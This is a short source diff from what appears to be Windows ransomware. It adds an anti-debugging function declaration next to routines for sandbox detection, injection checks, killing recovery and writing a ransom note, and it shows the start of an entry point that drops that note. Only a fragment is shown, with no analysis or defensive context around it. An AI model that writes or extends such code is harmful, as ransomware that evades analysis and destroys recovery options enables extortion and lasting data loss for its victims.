@@ -837,6 +837,7 @@ int _is_injected(void);
 int _sandbox(void);
 int _is_forced(void);
 void _kill_recovery(void);
+int _anti_debug();
 void entry() {
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(ransom_note, NOTE_FILE_NAME); ExitProcess(0); }
